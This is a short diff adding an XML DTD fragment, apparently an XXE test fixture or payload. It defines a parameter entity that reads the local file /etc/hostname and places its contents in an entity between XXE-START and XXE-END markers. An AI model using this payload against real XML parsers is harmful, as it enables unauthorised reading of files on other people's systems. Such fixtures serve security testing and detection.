@@ -1,0 +1,3 @@
+<!ENTITY % f SYSTEM "file:///etc/hostname">
+<!ENTITY % w "<!ENTITY send 'XXE-START[%f;]XXE-END'>">
+%w;
